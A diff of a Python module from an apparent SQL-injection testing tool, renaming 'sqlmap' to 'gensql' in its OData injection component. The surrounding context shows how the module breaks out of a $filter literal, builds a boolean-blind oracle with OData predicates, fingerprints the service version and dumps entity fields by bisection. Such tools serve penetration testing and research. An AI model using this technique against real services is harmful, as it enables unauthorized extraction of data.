@@ -11,7 +11,7 @@ OData injection ('--odata').
 An application that builds an OData '$filter' from user input (?name= -> $filter=Name eq '<name>')
 hands over the whole filter expression language. Breaking out of the string literal turns the filter
 into an attacker-controlled boolean, which is a boolean-based blind oracle: the entity set the query
-returns is populated or empty according to a condition sqlmap controls.
+returns is populated or empty according to a condition gensql controls.
 
   detect   break the literal, then confirm a reproducible true/false differential (1 eq 1 vs 1 eq 2)
   confirm  an OData-only construct (length()/startswith() on a literal) that plain SQL does not parse,
@@ -55,7 +55,7 @@ from lib.core.settings import ODATA_KEY_CANDIDATES
 from lib.core.settings import ODATA_MAX_KEY
 from lib.core.settings import ODATA_MAX_LENGTH
 from lib.core.settings import ODATA_MAX_RECORDS
-from lib.core.settings import SQLMAP_ENVIRONMENT_PREFIX
+from lib.core.settings import GENSQL_ENVIRONMENT_PREFIX
 from lib.core.settings import UPPER_RATIO_BOUND
 from lib.request.connect import Connect as Request
 from lib.utils.xrange import xrange
@@ -154,7 +154,7 @@ def _replaceSegment(place, parameter, value):
 
 
 def _send(place, parameter, value, raw=False):
-    """One HTTP request with the target parameter set to `value`, reusing sqlmap's request machinery.
+    """One HTTP request with the target parameter set to `value`, reusing gensql's request machinery.
     `raw=True` keeps a 4xx/5xx body (a $filter parser diagnostic is served as 400) which the boolean
     oracle must never see.
 
@@ -248,8 +248,8 @@ def _wrap(boundary, predicate):
 # plain-SQL equivalent, so a true/false divergence attributes the finding to OData rather than SQL. No
 # property name is needed, so this runs before any field is known.
 _ODATA_PREDICATES = (
-    ("length('%s') eq 6" % ("sqlmap"), "length('%s') eq 5" % ("sqlmap")),
-    ("startswith('sqlmap','sql')", "startswith('sqlmap','xyz')"),
+    ("length('%s') eq 6" % ("gensql"), "length('%s') eq 5" % ("gensql")),
+    ("startswith('gensql','sql')", "startswith('gensql','xyz')"),
 )
 
 
@@ -269,8 +269,8 @@ def _fingerprintVersion(oracle):
     error: raising would abort the scan before the finding is even reported, and it would do so on
     exactly the v2/v3 services the second branch exists to name."""
 
-    for expression, version in (("contains('sqlmap','sql')", "v4"),
-                                ("substringof('sql','sqlmap')", "v2/v3")):
+    for expression, version in (("contains('gensql','sql')", "v4"),
+                                ("substringof('sql','gensql')", "v2/v3")):
         try:
             if oracle(expression):
                 return version
@@ -419,7 +419,7 @@ def _findKeyAndEntities(place, parameter, boundary, emptyPage, errorSurface=True
         if present:
             if len(present) >= ODATA_MAX_RECORDS:
                 logger.warning("stopped at the %d-entity cap, so further entities are left undumped "
-                               "(raise it with %s_ODATA_MAX_RECORDS)" % (ODATA_MAX_RECORDS, SQLMAP_ENVIRONMENT_PREFIX))
+                               "(raise it with %s_ODATA_MAX_RECORDS)" % (ODATA_MAX_RECORDS, GENSQL_ENVIRONMENT_PREFIX))
             return candidate, present
     return None, []
 
@@ -471,7 +471,7 @@ def _inferField(oracle, key, keyValue, field, maxLen=ODATA_MAX_LENGTH, useIn=Non
             # the bisection is bounded, so a value at the bound is a FLOOR, not a measurement - saying
             # nothing here hands back a prefix that reads exactly like a complete value
             logger.warning("property '%s' is at least %d characters; the recovered value is truncated "
-                           "at the cap (raise it with %s_ODATA_MAX_LENGTH)" % (field, maxLen, SQLMAP_ENVIRONMENT_PREFIX))
+                           "at the cap (raise it with %s_ODATA_MAX_LENGTH)" % (field, maxLen, GENSQL_ENVIRONMENT_PREFIX))
 
         chars = []
         for pos in xrange(length):
